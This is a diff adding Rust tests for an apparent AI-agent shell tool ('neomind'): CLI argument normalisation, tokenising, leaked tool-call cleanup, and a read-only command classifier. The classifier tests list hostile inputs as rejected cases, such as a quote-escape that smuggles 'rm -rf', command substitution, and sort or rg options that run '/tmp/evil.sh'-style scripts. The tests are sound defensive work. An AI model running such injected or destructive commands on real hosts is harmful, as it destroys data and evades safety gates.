+        );
+        // Without a positional ID (including `--json` or `--id`), do NOT strip.
+        assert_eq!(
+            norm("neomind rule disable --param id=r-123"),
+            vec!["neomind", "rule", "disable", "--param", "id=r-123"]
+        );
+        assert_eq!(
+            norm("neomind --json rule disable --param id=r-123"),
+            vec!["neomind", "--json", "rule", "disable", "--param", "id=r-123"]
+        );
+        assert_eq!(
+            norm("neomind rule disable --id r-123 --param enabled=false"),
+            vec![
+                "neomind",
+                "rule",
+                "disable",
+                "--id",
+                "r-123",
+                "--param",
+                "enabled=false"
+            ]
+        );
+        // 2) Native `--params` / `--param` commands remain untouched.
+        assert_eq!(
+            norm("neomind device control pump-1 set_speed --params '{\"rpm\":1200}'"),
+            vec![
+                "neomind",
+                "device",
+                "control",
+                "pump-1",
+                "set_speed",
+                "--params",
+                "{\"rpm\":1200}"
+            ]
+        );
+        assert_eq!(
+            norm(
+                "neomind message channel-create --name alerts --type webhook --param url=http://127.0.0.1:9999"
+            ),
+            vec![
+                "neomind",
+                "message",
+                "channel-create",
+                "--name",
+                "alerts",
+                "--type",
+                "webhook",
+                "--param",
+                "url=http://127.0.0.1:9999"
+            ]
+        );
+        // 3) `dashboard snapshot` rewrites image-format `--format png|jpg|ek410-frame|ek410` while keeping `--format json|text`.
+        assert_eq!(
+            norm("neomind dashboard snapshot dash-1 --format ek410-frame --share-url"),
+            vec![
+                "neomind",
+                "dashboard",
+                "snapshot",
+                "dash-1",
+                "--image-format",
+                "ek410-frame",
+                "--share-url"
+            ]
+        );
+        assert_eq!(
+            norm("neomind dashboard snapshot dash-1 --format ek410 --share-url"),
+            vec![
+                "neomind",
+                "dashboard",
+                "snapshot",
+                "dash-1",
+                "--image-format",
+                "ek410",
+                "--share-url"
+            ]
+        );
+        assert_eq!(
+            norm("neomind dashboard snapshot dash-1 --format=jpg --format json"),
+            vec![
+                "neomind",
+                "dashboard",
+                "snapshot",
+                "dash-1",
+                "--image-format=jpg",
+                "--format",
+                "json"
+            ]
+        );
+        assert_eq!(
+            norm("neomind dashboard list --format json"),
+            vec!["neomind", "dashboard", "list", "--format", "json"]
+        );
+        // 4) JSON-payload commands keep `--params <JSON>` untouched so clap emits
+        //    the structured `misplaced_primary_json_flag_tip` guidance.
+        assert_eq!(
+            norm("neomind dashboard add-components dash-1 --params '[{\"type\":\"text\"}]'"),
+            vec![
+                "neomind",
+                "dashboard",
+                "add-components",
+                "dash-1",
+                "--params",
+                "[{\"type\":\"text\"}]"
+            ]
+        );
+    }
+
+    #[test]
+    fn tokenize_neomind_command_quotes_bare_rule_operators_without_swallowing_real_redirects() {
+        assert_eq!(
+            tokenize_neomind_command(
+                "neomind rule create --name temp_high --trigger-device s1 --metric temp_c --operator > --threshold 30"
+            )
+            .unwrap(),
+            vec![
+                "neomind",
+                "rule",
+                "create",
+                "--name",
+                "temp_high",
+                "--trigger-device",
+                "s1",
+                "--metric",
+                "temp_c",
+                "--operator",
+                ">",
+                "--threshold",
+                "30"
+            ]
+        );
+        assert_eq!(
+            tokenize_neomind_command("neomind rule create --operator=>= --threshold 8").unwrap(),
+            vec![
+                "neomind",
+                "rule",
+                "create",
+                "--operator=>=",
+                "--threshold",
+                "8"
+            ]
+        );
+        assert!(
+            tokenize_neomind_command("neomind rule create --operator >file").is_err(),
+            "attached redirection target must still be rejected as shell construct"
+        );
+        assert!(
+            tokenize_neomind_command("neomind device list > /tmp/out").is_err(),
+            "real shell redirection must still be rejected as shell construct"
+        );
+    }
+
+    #[test]
+    fn recovery_hint_catches_bare_system_info_and_channel_list_subcommands() {
+        let sys_hint =
+            ShellTool::recovery_hint("neomind system-info", "", "error: unrecognized subcommand")
+                .expect("system-info hint");
+        assert!(sys_hint.contains("neomind system info"));
+        assert!(sys_hint.contains("neomind device list"));
+
+        let ch_hint =
+            ShellTool::recovery_hint("neomind channel-list", "", "error: unrecognized subcommand")
+                .expect("channel-list hint");
+        assert!(ch_hint.contains("neomind message channel-list"));
+    }
+
+    #[test]
+    fn sanitize_leaked_xml_tool_fragments_extracts_json_params_and_cleans_command() {
+        let mut args = json!({
+            "command": "neomind dashboard add-components dash-1 --params</arg_key><arg_value>{\"params\":[{\"id\":\"gauge-1\",\"type\":\"gauge\"}]}"
+        });
+        super::sanitize_leaked_xml_tool_fragments(&mut args);
+        assert_eq!(
+            args["command"].as_str().unwrap(),
+            "neomind dashboard add-components dash-1"
+        );
+        assert_eq!(args["params"]["params"][0]["type"], "gauge");
+        validate_extension_params_sources(&args)
+            .expect("double-wrapped params extracted from leaked XML must validate cleanly");
+
+        // Normal shell redirections must NEVER be touched.
+        let mut redir = json!({"command": "echo hi > /tmp/out.txt"});
+        super::sanitize_leaked_xml_tool_fragments(&mut redir);
+        assert_eq!(redir["command"], "echo hi > /tmp/out.txt");
+        assert!(redir.get("params").is_none());
+    }
+
+    #[test]
+    fn tokenize_neomind_command_preserves_quotes_in_equals_inline_json() {
+        let cmd = r#"neomind dashboard add-components dash-1 --params={"components":[{"id":"gauge-1","type":"gauge"}]}"#;
+        let argv = tokenize_neomind_command(cmd).expect("inline = json must tokenize");
+        assert_eq!(
+            argv,
+            vec![
+                "neomind",
+                "dashboard",
+                "add-components",
+                "dash-1",
+                "--params",
+                r#"{"components":[{"id":"gauge-1","type":"gauge"}]}"#,
+            ]
+        );
+    }
+
+    #[tokio::test]
+    async fn duplicate_identical_json_allowed_and_deduped_for_config_and_set() {
+        let cfg_args = json!({
+            "command": "neomind message channel-create --name alerts --type webhook --config '{\"url\":\"http://127.0.0.1:9999\"}'",
+            "params": {"url": "http://127.0.0.1:9999"}
+        });
+        validate_extension_params_sources(&cfg_args)
+            .expect("identical --config and shell params must be allowed");
+
+        let set_args = json!({
+            "command": "neomind dashboard update-component d1 --component-id c1 --params '{\"title\":\"Battery\"}'",
+            "params": {"title": "Battery"}
+        });
+        validate_extension_params_sources(&set_args)
+            .expect("identical --params alias for --set and shell params must be allowed");
+
+        let ctx = extension_invoke_host_context_from_args(&set_args).expect("host ctx");
+        let argv = vec![
+            "neomind".into(),
+            "dashboard".into(),
+            "update-component".into(),
+            "d1".into(),
+            "--component-id".into(),
+            "c1".into(),
+            "--params".into(),
+            r#"{"title":"Battery"}"#.into(),
+        ];
+        let out = neomind_cli_ops::dispatch::with_extension_invoke_host_context(ctx, async {
+            inject_structured_json_argv(argv)
+        })
+        .await
+        .expect("dedup update-component inject");
+        assert_eq!(out.iter().filter(|t| *t == "--params").count(), 0);
+        assert_eq!(out.iter().filter(|t| *t == "--set").count(), 1);
+    }
+
+    #[test]
+    fn normalize_leaked_shell_params_flags_strips_agent_control_trailing_param() {
+        use super::normalize_leaked_shell_params_flags;
+        let argv =
+            tokenize_neomind_command("neomind agent control ag-1 paused --param status=paused")
+                .unwrap();
+        let cleaned = normalize_leaked_shell_params_flags(argv);
+        assert_eq!(
+            cleaned,
+            vec!["neomind", "agent", "control", "ag-1", "paused"]
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn test_resolve_unix_shell_disables_login_on_linux_and_keeps_on_macos() {
+        use super::resolve_unix_shell;
+
+        // Linux disables `-l` so `/etc/profile` cannot overwrite PATH or fire
+        // login-only hooks (e.g. `amixer set Master 70%`).
+        assert_eq!(
+            resolve_unix_shell(Some("/bin/bash"), true, |_| true),
+            ("/bin/bash".to_string(), false)
+        );
+        // macOS retains `-l` for valid user shells.
+        assert_eq!(
+            resolve_unix_shell(Some(" /bin/zsh "), false, |_| true),
+            ("/bin/zsh".to_string(), true)
+        );
+        // Empty, missing, or stub shells fall back to `/bin/sh` without `-l`.
+        assert_eq!(
+            resolve_unix_shell(None, false, |_| true),
+            ("/bin/sh".to_string(), false)
+        );
+        assert_eq!(
+            resolve_unix_shell(Some(""), false, |_| true),
+            ("/bin/sh".to_string(), false)
+        );
+        assert_eq!(
+            resolve_unix_shell(Some("/usr/sbin/nologin"), false, |_| true),
+            ("/bin/sh".to_string(), false)
+        );
+        assert_eq!(
+            resolve_unix_shell(Some("/bin/false"), false, |_| true),
+            ("/bin/sh".to_string(), false)
+        );
+        assert_eq!(
+            resolve_unix_shell(Some("/nonexistent/shell"), false, |_| false),
+            ("/bin/sh".to_string(), false)
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn test_posix_single_quote_and_login_path_wrap() {
+        use super::{posix_single_quote, wrap_login_command_with_path};
+        use std::os::unix::fs::PermissionsExt;
+
+        let tricky = "/tmp/my 'dir' $HOME";
+        assert_eq!(posix_single_quote(tricky), "'/tmp/my '\\''dir'\\'' $HOME'");
+
+        let tmp = tempfile::tempdir().unwrap();
+        let bin_dir = tmp.path().join("bin 'quoted' $x");
+        std::fs::create_dir_all(&bin_dir).unwrap();
+        let fake_neomind = bin_dir.join("fake-neomind-probe");
+        std::fs::write(&fake_neomind, "#!/bin/sh\necho \"probe-ok:$1\"\nexit 42\n").unwrap();
+        let mut perms = std::fs::metadata(&fake_neomind).unwrap().permissions();
+        perms.set_mode(0o755);
+        std::fs::set_permissions(&fake_neomind, perms).unwrap();
+
+        // Simulate a login profile resetting PATH right before the wrapped command runs.
+        let inner = wrap_login_command_with_path(
+            "fake-neomind-probe hello",
+            &bin_dir.display().to_string(),
+        );
+        let script = format!("export PATH=\"/usr/bin:/bin\"\n{}", inner);
+        let output = std::process::Command::new("/bin/sh")
+            .arg("-c")
+            .arg(script)
+            .output()
+            .unwrap();
+        assert_eq!(output.status.code(), Some(42));
+        assert_eq!(
+            String::from_utf8_lossy(&output.stdout).trim(),
+            "probe-ok:hello"
+        );
+    }
+
+    #[test]
+    fn classify_shell_recognizes_proven_readonly_host_pipelines_and_rejects_writes() {
+        assert!(is_proven_readonly_host_shell(
+            "find /tmp/foo -type f -name '*.jpg' 2>/dev/null | wc -l"
+        ));
+        assert!(is_proven_readonly_host_shell("ls -la /tmp && df -h"));
+        assert!(is_proven_readonly_host_shell(
+            "neomind device history 9999 2>/dev/null | grep image"
+        ));
+        assert!(is_proven_readonly_host_shell(
+            "unzip -l /tmp/archive.zip | head -20"
+        ));
+
+        assert!(!is_proven_readonly_host_shell(
+            "find /tmp/foo -type f -delete"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "find /tmp/foo -exec rm {} +"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "unzip -o /tmp/archive.zip -d /tmp/out"
+        ));
+        assert!(!is_proven_readonly_host_shell("cat /tmp/a > /tmp/b"));
+        assert!(!is_proven_readonly_host_shell("echo \"$(rm -rf /tmp/x)\""));
+        assert!(!is_proven_readonly_host_shell("sort -o /tmp/out /tmp/in"));
+        assert!(!is_proven_readonly_host_shell("sort -uo /tmp/out /tmp/in"));
+        assert!(!is_proven_readonly_host_shell(
+            "sort --compress-program=/tmp/evil.sh /tmp/in"
+        ));
+        assert!(!is_proven_readonly_host_shell("uniq /tmp/in /tmp/out"));
+        assert!(is_proven_readonly_host_shell("uniq -c /tmp/in"));
+        assert!(!is_proven_readonly_host_shell(
+            "unzip /tmp/archive.zip -x -l"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "rg --pre /tmp/mutate.sh pat /tmp/file"
+        ));
+        assert!(!is_proven_readonly_host_shell("date -s 12:00:00"));
+        assert!(!is_proven_readonly_host_shell("date -us2026-01-01"));
+        assert!(!is_proven_readonly_host_shell("date --se=2026-01-01"));
+        assert!(!is_proven_readonly_host_shell("date -f \"+%Y\" \"+2026\""));
+        assert!(is_proven_readonly_host_shell("date +%Y-%m-%d"));
+        assert!(!is_proven_readonly_host_shell("./ls /tmp"));
+        assert!(!is_proven_readonly_host_shell("/bin/../../tmp/ls /tmp"));
+        assert!(!is_proven_readonly_host_shell(
+            "ls $'\\''; rm -rf /tmp/x #'"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "sort --out=/tmp/pwn /tmp/in"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "sort --compress=/tmp/evil /tmp/in"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "sort --co=/tmp/evil /tmp/in"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "unzip -P -l /tmp/archive.zip"
+        ));
+        assert!(!is_proven_readonly_host_shell(
+            "unzip -I -l /tmp/archive.zip"
+        ));
+        assert!(!is_proven_readonly_host_shell("date --s=2026-01-01"));
+        assert!(!is_proven_readonly_host_shell("date -f \"-j\" \"+2026\""));
+        assert!(!is_proven_readonly_host_shell("uniq /tmp/in -out"));
+        assert!(!is_proven_readonly_host_shell("find /tmp -{delete,print}"));
+        assert!(!is_proven_readonly_host_shell("uniq /tmp/{in,out}"));
+        assert!(is_proven_readonly_host_shell("grep \"a;b\" /tmp/f"));
+        assert!(ShellTool::resolve_shell_data_dir().is_absolute());
+
+        assert!(!is_proven_readonly_host_shell_args(&serde_json::json!({
+            "command": "neomind device list",
+            "params": { "k": "v" }
+        })));
+        assert!(is_proven_readonly_host_shell_args(&serde_json::json!({
+            "command": "find /tmp/foo -type f | wc -l"
+        })));
+
+        // Write-gate invariant: non-CLI host shell commands stay non-read_only at classify time.
+        assert!(!classify_shell_capability("echo hello-world").read_only);
+        assert!(!classify_shell_capability("find /tmp/foo -type f | wc -l").read_only);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn space_free_dir_symlink_rewrites_whitespace_paths_only() {
+        let plain = std::path::Path::new("/tmp/neomind_plain_dir");
+        assert_eq!(
+            ShellTool::space_free_dir_symlink(plain, "neomind-data"),
+            plain
+        );
+
+        let tmp = tempfile::tempdir().unwrap();
+        let spaced = tmp.path().join("Application Support").join("NeoMind Data");
+        std::fs::create_dir_all(&spaced).unwrap();
+        let linked = ShellTool::space_free_dir_symlink(&spaced, "neomind-data");
+        assert!(
+            !linked.to_string_lossy().contains(' '),
+            "symlink path must not contain whitespace: {}",
+            linked.display()
+        );
+        assert_eq!(std::fs::read_link(&linked).unwrap(), spaced);
+        let _ = std::fs::remove_file(&linked);
+        if let Some(parent) = linked.parent() {
+            let _ = std::fs::remove_dir(parent);
+        }
+
+        // Non-space argument after existing-extension file path must not trigger split-path false positive.
+        assert!(subprocess_split_path_hint(
+            "python3 /app/script.py status",
+            "python3: can't open file '/app/script.py': [Errno 2] No such file or directory"
+        )
+        .is_none());
+    }
+}
